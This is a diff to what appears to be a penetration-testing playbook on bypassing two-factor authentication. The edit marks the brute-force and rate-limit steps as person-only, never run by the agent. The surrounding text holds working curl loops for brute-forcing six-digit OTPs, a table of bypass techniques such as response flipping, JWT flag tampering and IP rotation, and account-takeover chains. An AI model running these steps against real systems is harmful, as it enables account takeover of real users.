@@ -32,6 +32,7 @@ curl -s -i -X POST "https://<TARGET>/api/2fa/verify" \
   -H 'Content-Type: application/json' -H "Cookie: session=<HALF_AUTHED>" \
   -d '{"code":"000000"}'
 
+# PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 # 3. Rate-limit probe — burst 20 wrong codes
 for i in $(seq 1 20); do
   printf '%s ' "$(curl -s -o /dev/null -w '%{http_code}' -X POST \
@@ -48,12 +49,12 @@ done; echo
 | Response manipulation | server returns `{"success":false}` but client trusts it | intercept → flip to `true` |
 | Status-code tamper | 401 vs 200 only checked client-side | rewrite `401 → 200` in proxy |
 | Flag tamper | `mfa_required=true` in JWT/JSON | edit to `false`, resign / unsigned alg |
-| No rate limit | unlimited wrong OTPs | 6-digit OTP = 10⁶ — brute over hours |
+| No rate limit | unlimited wrong OTPs | 6-digit OTP = 10⁶ — brute over hours (person only) |
 | Per-IP limit only | limit on attacker IP, not on user | rotate IPs / X-Forwarded-For |
 | OTP reuse | same code valid after use | replay last code in a new session |
 | OTP no expiry | code from yesterday still works | mine old SMS / email |
 | Predictable OTP | seeded by `userid`/timestamp | precompute |
-| Backup-code abuse | unlimited tries, codes never expire / not invalidated | brute backup codes endpoint |
+| Backup-code abuse | unlimited tries, codes never expire / not invalidated | brute backup codes endpoint (person only) |
 | Race condition | two requests in flight — both succeed | parallel POSTs (HTTP/2 single-packet attack) |
 | Missing 2FA on flow | `/login` enforces, `/api/login` does not | use alternate endpoint |
 | Missing 2FA on password change | password change re-enables full session | reset → skip 2FA |
@@ -67,6 +68,8 @@ done; echo
 ## 3. Exploit PoC
 
 ### 3.1 Brute-force a 6-digit OTP (no rate limit)
+
+PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 ```bash
 COOKIE='session=<HALF_AUTHED>'
 for i in $(seq 0 999999); do
@@ -109,7 +112,7 @@ curl -s "https://<TARGET>/api/account" -H "Cookie: session=<HALF_AUTHED>"
 ```
 
 ## 4. Chains
-- **MFA bypass → ATO** is itself the chain endpoint. Pair with credential stuffing for scale.
+- **MFA bypass → ATO** is itself the chain endpoint. Pair with credential stuffing for scale (person only).
 - **Password reset skips 2FA → ATO**: phish/reset email → straight in.
 - **Remember-me theft via XSS → permanent 2FA bypass** even after password change.
 - **Enrollment race → persistent ATO**: attacker becomes the legitimate 2FA owner.
@@ -117,7 +120,7 @@ curl -s "https://<TARGET>/api/account" -H "Cookie: session=<HALF_AUTHED>"
 ## 5. Tools
 - Burp Suite + **Turbo Intruder** (race conditions, single-packet attack)
 - Burp **Match-and-Replace** rules for response-flip
-- `ffuf` / `hydra http-post-form` for OTP brute when no JS guard
+- `ffuf` / `hydra http-post-form` for OTP brute when no JS guard (person only)
 - **mitmproxy** scripts for live JSON tamper
 
 ## Decision Gate: MFA bypass confirmed → exploitation
